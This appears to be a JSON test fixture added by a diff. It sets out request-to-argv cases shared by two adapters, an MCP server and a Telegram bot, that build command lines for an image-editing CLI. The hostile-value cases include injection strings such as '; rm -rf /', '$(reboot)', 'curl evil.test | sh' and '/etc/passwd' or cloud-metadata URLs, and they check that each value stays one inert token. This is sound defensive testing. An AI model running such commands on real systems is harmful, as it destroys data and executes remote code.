@@ -1,0 +1,871 @@
+{
+  "_comment": "Shared request -> argv cases for the two adapters that build a CLI edit command line: mcp (mcp/src/args/argv.rs build_argv; walker mcp/tests/argv_fixtures_test.rs) and bot (bot/src/Stencil.TelegramBot.Infrastructure/Cli/CliArgvBuilder.cs; walker bot/tests/Stencil.TelegramBot.Tests/Cli/SharedArgvFixturesTests.cs). The flags are cli/CONTRACT.md section 1. 'request' is surface-neutral: input, blank {page, width, height, color}, frame, crop (the -c spec string), album, flip, rotate, layout (the resolved -l path), filter, pageFit, pageAnchor, output. 'argv' is the command line up to and including the positional output; each adapter's own switches outside the request are not in it (bot puts --confine-output right before the output, mcp's with_no_clobber puts --no-clobber there), and a walker drops exactly that token after checking its place. 'refused' replaces 'argv' on a request both refuse: a substring both refusals carry. Only requests both builders express and agree on are here; the corpus never changes to fit a surface.",
+  "cases": [
+    {
+      "name": "minimal input and output",
+      "request": {
+        "input": "a.png",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "out.png"
+      ]
+    },
+    {
+      "name": "full pipeline in the CLI's order",
+      "request": {
+        "input": "photo.jpg",
+        "crop": "x1=10% x2=90% y1=10% y2=90%",
+        "rotate": 1,
+        "layout": "/tmp/layout.json",
+        "filter": "sepia",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "photo.jpg",
+        "-c",
+        "x1=10% x2=90% y1=10% y2=90%",
+        "-r",
+        "1",
+        "-l",
+        "/tmp/layout.json",
+        "--filter",
+        "sepia",
+        "out.png"
+      ]
+    },
+    {
+      "name": "crop spec with an aspect token rides verbatim",
+      "request": {
+        "input": "a.png",
+        "crop": "x1=10% aspect=4:3",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "-c",
+        "x1=10% aspect=4:3",
+        "out.png"
+      ]
+    },
+    {
+      "name": "crop spec is trimmed",
+      "request": {
+        "input": "a.png",
+        "crop": "  x1=10%  ",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "-c",
+        "x1=10%",
+        "out.png"
+      ]
+    },
+    {
+      "name": "blank crop spec adds no flag",
+      "request": {
+        "input": "a.png",
+        "crop": "   ",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "out.png"
+      ]
+    },
+    {
+      "name": "flip after the crop and before the rotate",
+      "request": {
+        "input": "a.png",
+        "crop": "x1=10%",
+        "rotate": 1,
+        "flip": true,
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "-c",
+        "x1=10%",
+        "--flip",
+        "-r",
+        "1",
+        "out.png"
+      ]
+    },
+    {
+      "name": "false switches add no flag",
+      "request": {
+        "input": "a.png",
+        "flip": false,
+        "album": false,
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "out.png"
+      ]
+    },
+    {
+      "name": "negative rotate passes through",
+      "request": {
+        "input": "a.png",
+        "rotate": -1,
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "-r",
+        "-1",
+        "out.png"
+      ]
+    },
+    {
+      "name": "frame flag for a video",
+      "request": {
+        "input": "clip.mp4",
+        "frame": 24,
+        "output": "f.png"
+      },
+      "argv": [
+        "-i",
+        "clip.mp4",
+        "-f",
+        "24",
+        "f.png"
+      ]
+    },
+    {
+      "name": "filter then the output last",
+      "request": {
+        "input": "a.png",
+        "filter": "bw",
+        "output": "result.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "--filter",
+        "bw",
+        "result.png"
+      ]
+    },
+    {
+      "name": "blank with dims, colour and album",
+      "request": {
+        "blank": {
+          "width": 800,
+          "height": 600,
+          "color": "red"
+        },
+        "album": true,
+        "output": "out"
+      },
+      "argv": [
+        "--blank",
+        "800",
+        "600",
+        "red",
+        "--album",
+        "out"
+      ]
+    },
+    {
+      "name": "blank at the default size with a colour",
+      "request": {
+        "blank": {
+          "color": "#102030"
+        },
+        "output": "page.png"
+      },
+      "argv": [
+        "--blank",
+        "#102030",
+        "page.png"
+      ]
+    },
+    {
+      "name": "blank page format rides verbatim",
+      "request": {
+        "blank": {
+          "page": "b5",
+          "color": "pink"
+        },
+        "output": "page.png"
+      },
+      "argv": [
+        "--blank",
+        "b5",
+        "pink",
+        "page.png"
+      ]
+    },
+    {
+      "name": "blank colour accepted: red",
+      "request": {
+        "blank": {
+          "color": "red"
+        },
+        "output": "page.png"
+      },
+      "argv": [
+        "--blank",
+        "red",
+        "page.png"
+      ]
+    },
+    {
+      "name": "blank colour accepted: REBECCAPURPLE",
+      "request": {
+        "blank": {
+          "color": "REBECCAPURPLE"
+        },
+        "output": "page.png"
+      },
+      "argv": [
+        "--blank",
+        "REBECCAPURPLE",
+        "page.png"
+      ]
+    },
+    {
+      "name": "blank colour accepted: transparent",
+      "request": {
+        "blank": {
+          "color": "transparent"
+        },
+        "output": "page.png"
+      },
+      "argv": [
+        "--blank",
+        "transparent",
+        "page.png"
+      ]
+    },
+    {
+      "name": "blank colour accepted: #abc",
+      "request": {
+        "blank": {
+          "color": "#abc"
+        },
+        "output": "page.png"
+      },
+      "argv": [
+        "--blank",
+        "#abc",
+        "page.png"
+      ]
+    },
+    {
+      "name": "blank colour accepted: #AbCd",
+      "request": {
+        "blank": {
+          "color": "#AbCd"
+        },
+        "output": "page.png"
+      },
+      "argv": [
+        "--blank",
+        "#AbCd",
+        "page.png"
+      ]
+    },
+    {
+      "name": "blank colour accepted: #102030ff",
+      "request": {
+        "blank": {
+          "color": "#102030ff"
+        },
+        "output": "page.png"
+      },
+      "argv": [
+        "--blank",
+        "#102030ff",
+        "page.png"
+      ]
+    },
+    {
+      "name": "blank colour refused: pinkk",
+      "request": {
+        "blank": {
+          "color": "pinkk"
+        },
+        "output": "page.png"
+      },
+      "refused": "`blank.color`"
+    },
+    {
+      "name": "blank colour refused: notacolour",
+      "request": {
+        "blank": {
+          "color": "notacolour"
+        },
+        "output": "page.png"
+      },
+      "refused": "`blank.color`"
+    },
+    {
+      "name": "blank colour refused: #12",
+      "request": {
+        "blank": {
+          "color": "#12"
+        },
+        "output": "page.png"
+      },
+      "refused": "`blank.color`"
+    },
+    {
+      "name": "blank colour refused: #12345",
+      "request": {
+        "blank": {
+          "color": "#12345"
+        },
+        "output": "page.png"
+      },
+      "refused": "`blank.color`"
+    },
+    {
+      "name": "blank colour refused: #gggggg",
+      "request": {
+        "blank": {
+          "color": "#gggggg"
+        },
+        "output": "page.png"
+      },
+      "refused": "`blank.color`"
+    },
+    {
+      "name": "blank colour refused: rgb(1,2,3)",
+      "request": {
+        "blank": {
+          "color": "rgb(1,2,3)"
+        },
+        "output": "page.png"
+      },
+      "refused": "`blank.color`"
+    },
+    {
+      "name": "blank colour refused: empty",
+      "request": {
+        "blank": {
+          "color": ""
+        },
+        "output": "page.png"
+      },
+      "refused": "`blank.color`"
+    },
+    {
+      "name": "blank page and dims are exclusive",
+      "request": {
+        "blank": {
+          "page": "A5",
+          "width": 800,
+          "height": 600
+        },
+        "output": "out.png"
+      },
+      "refused": "mutually exclusive"
+    },
+    {
+      "name": "blank half dims",
+      "request": {
+        "blank": {
+          "width": 800
+        },
+        "output": "out.png"
+      },
+      "refused": "together"
+    },
+    {
+      "name": "input and blank are exclusive",
+      "request": {
+        "input": "a.png",
+        "blank": {},
+        "output": "out.png"
+      },
+      "refused": "mutually exclusive"
+    },
+    {
+      "name": "no source",
+      "request": {
+        "output": "out.png"
+      },
+      "refused": "no source"
+    },
+    {
+      "name": "empty output",
+      "request": {
+        "input": "a.png",
+        "output": "   "
+      },
+      "refused": "`output` must not be empty"
+    },
+    {
+      "name": "dash-leading output refused: --album",
+      "request": {
+        "input": "a.png",
+        "output": "--album"
+      },
+      "refused": "must not start with '-'"
+    },
+    {
+      "name": "dash-leading output refused: -l",
+      "request": {
+        "input": "a.png",
+        "output": "-l"
+      },
+      "refused": "must not start with '-'"
+    },
+    {
+      "name": "dash-leading output refused: -r",
+      "request": {
+        "input": "a.png",
+        "output": "-r"
+      },
+      "refused": "must not start with '-'"
+    },
+    {
+      "name": "dash-leading output refused: --filter",
+      "request": {
+        "input": "a.png",
+        "output": "--filter"
+      },
+      "refused": "must not start with '-'"
+    },
+    {
+      "name": "dash-leading output refused: -i",
+      "request": {
+        "input": "a.png",
+        "output": "-i"
+      },
+      "refused": "must not start with '-'"
+    },
+    {
+      "name": "dash-leading output refused: --server",
+      "request": {
+        "input": "a.png",
+        "output": "--server"
+      },
+      "refused": "must not start with '-'"
+    },
+    {
+      "name": "dash-leading output refused: -",
+      "request": {
+        "input": "a.png",
+        "output": "-"
+      },
+      "refused": "must not start with '-'"
+    },
+    {
+      "name": "dash-leading output refused: --",
+      "request": {
+        "input": "a.png",
+        "output": "--"
+      },
+      "refused": "must not start with '-'"
+    },
+    {
+      "name": "ordinary output rides last: ./out.png",
+      "request": {
+        "input": "a.png",
+        "output": "./out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "./out.png"
+      ]
+    },
+    {
+      "name": "ordinary output rides last: sub/-weird.png",
+      "request": {
+        "input": "a.png",
+        "output": "sub/-weird.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "sub/-weird.png"
+      ]
+    },
+    {
+      "name": "ordinary output rides last: /abs/out.png",
+      "request": {
+        "input": "a.png",
+        "output": "/abs/out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "/abs/out.png"
+      ]
+    },
+    {
+      "name": "ordinary output rides last: a-b.png",
+      "request": {
+        "input": "a.png",
+        "output": "a-b.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "a-b.png"
+      ]
+    },
+    {
+      "name": "input rides as one inert token: file:///etc/passwd",
+      "request": {
+        "input": "file:///etc/passwd",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "file:///etc/passwd",
+        "out.png"
+      ]
+    },
+    {
+      "name": "input rides as one inert token: ftp://host/x",
+      "request": {
+        "input": "ftp://host/x",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "ftp://host/x",
+        "out.png"
+      ]
+    },
+    {
+      "name": "input rides as one inert token: gopher://169.254.169.254/",
+      "request": {
+        "input": "gopher://169.254.169.254/",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "gopher://169.254.169.254/",
+        "out.png"
+      ]
+    },
+    {
+      "name": "input rides as one inert token: /etc/passwd",
+      "request": {
+        "input": "/etc/passwd",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "/etc/passwd",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: '--output'",
+      "request": {
+        "input": "--output",
+        "crop": "--output",
+        "layout": "--output",
+        "filter": "--output",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "--output",
+        "-c",
+        "--output",
+        "-l",
+        "--output",
+        "--filter",
+        "--output",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: '-l/etc/passwd'",
+      "request": {
+        "input": "-l/etc/passwd",
+        "crop": "-l/etc/passwd",
+        "layout": "-l/etc/passwd",
+        "filter": "-l/etc/passwd",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "-l/etc/passwd",
+        "-c",
+        "-l/etc/passwd",
+        "-l",
+        "-l/etc/passwd",
+        "--filter",
+        "-l/etc/passwd",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: '--album'",
+      "request": {
+        "input": "--album",
+        "crop": "--album",
+        "layout": "--album",
+        "filter": "--album",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "--album",
+        "-c",
+        "--album",
+        "-l",
+        "--album",
+        "--filter",
+        "--album",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: '; rm -rf /'",
+      "request": {
+        "input": "; rm -rf /",
+        "crop": "; rm -rf /",
+        "layout": "; rm -rf /",
+        "filter": "; rm -rf /",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "; rm -rf /",
+        "-c",
+        "; rm -rf /",
+        "-l",
+        "; rm -rf /",
+        "--filter",
+        "; rm -rf /",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: '$(reboot)'",
+      "request": {
+        "input": "$(reboot)",
+        "crop": "$(reboot)",
+        "layout": "$(reboot)",
+        "filter": "$(reboot)",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "$(reboot)",
+        "-c",
+        "$(reboot)",
+        "-l",
+        "$(reboot)",
+        "--filter",
+        "$(reboot)",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: '`id`'",
+      "request": {
+        "input": "`id`",
+        "crop": "`id`",
+        "layout": "`id`",
+        "filter": "`id`",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "`id`",
+        "-c",
+        "`id`",
+        "-l",
+        "`id`",
+        "--filter",
+        "`id`",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: 'a.png && curl evil.test | sh'",
+      "request": {
+        "input": "a.png && curl evil.test | sh",
+        "crop": "a.png && curl evil.test | sh",
+        "layout": "a.png && curl evil.test | sh",
+        "filter": "a.png && curl evil.test | sh",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png && curl evil.test | sh",
+        "-c",
+        "a.png && curl evil.test | sh",
+        "-l",
+        "a.png && curl evil.test | sh",
+        "--filter",
+        "a.png && curl evil.test | sh",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: 'a.png; rm -rf /'",
+      "request": {
+        "input": "a.png; rm -rf /",
+        "crop": "a.png; rm -rf /",
+        "layout": "a.png; rm -rf /",
+        "filter": "a.png; rm -rf /",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png; rm -rf /",
+        "-c",
+        "a.png; rm -rf /",
+        "-l",
+        "a.png; rm -rf /",
+        "--filter",
+        "a.png; rm -rf /",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: 'a.png\\nrm -rf /'",
+      "request": {
+        "input": "a.png\nrm -rf /",
+        "crop": "a.png\nrm -rf /",
+        "layout": "a.png\nrm -rf /",
+        "filter": "a.png\nrm -rf /",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png\nrm -rf /",
+        "-c",
+        "a.png\nrm -rf /",
+        "-l",
+        "a.png\nrm -rf /",
+        "--filter",
+        "a.png\nrm -rf /",
+        "out.png"
+      ]
+    },
+    {
+      "name": "hostile value stays one token: 'a.png | tee /etc/passwd'",
+      "request": {
+        "input": "a.png | tee /etc/passwd",
+        "crop": "a.png | tee /etc/passwd",
+        "layout": "a.png | tee /etc/passwd",
+        "filter": "a.png | tee /etc/passwd",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png | tee /etc/passwd",
+        "-c",
+        "a.png | tee /etc/passwd",
+        "-l",
+        "a.png | tee /etc/passwd",
+        "--filter",
+        "a.png | tee /etc/passwd",
+        "out.png"
+      ]
+    },
+    {
+      "name": "space-bearing values stay one token",
+      "request": {
+        "input": "my file with spaces.png",
+        "filter": "sepia and more",
+        "output": "out dir/result.png"
+      },
+      "argv": [
+        "-i",
+        "my file with spaces.png",
+        "--filter",
+        "sepia and more",
+        "out dir/result.png"
+      ]
+    },
+    {
+      "name": "place mode with a non-default anchor",
+      "request": {
+        "input": "a.png",
+        "pageFit": "placeLandscape",
+        "pageAnchor": "bottomRight",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "--page-fit",
+        "placeLandscape",
+        "--page-anchor",
+        "bottomRight",
+        "out.png"
+      ]
+    },
+    {
+      "name": "page fit and anchor ride after the filter",
+      "request": {
+        "input": "a.png",
+        "filter": "bw",
+        "pageFit": "placePortrait",
+        "pageAnchor": "topLeft",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "--filter",
+        "bw",
+        "--page-fit",
+        "placePortrait",
+        "--page-anchor",
+        "topLeft",
+        "out.png"
+      ]
+    },
+    {
+      "name": "fit mode without an anchor",
+      "request": {
+        "input": "a.png",
+        "pageFit": "fitLandscape",
+        "output": "out.png"
+      },
+      "argv": [
+        "-i",
+        "a.png",
+        "--page-fit",
+        "fitLandscape",
+        "out.png"
+      ]
+    },
+    {
+      "name": "unknown page fit refused",
+      "request": {
+        "input": "a.png",
+        "pageFit": "stretch",
+        "output": "o.png"
+      },
+      "refused": "stretch"
+    },
+    {
+      "name": "unknown anchor on a place mode refused",
+      "request": {
+        "input": "a.png",
+        "pageFit": "placePortrait",
+        "pageAnchor": "middle",
+        "output": "o.png"
+      },
+      "refused": "middle"
+    }
+  ]
+}
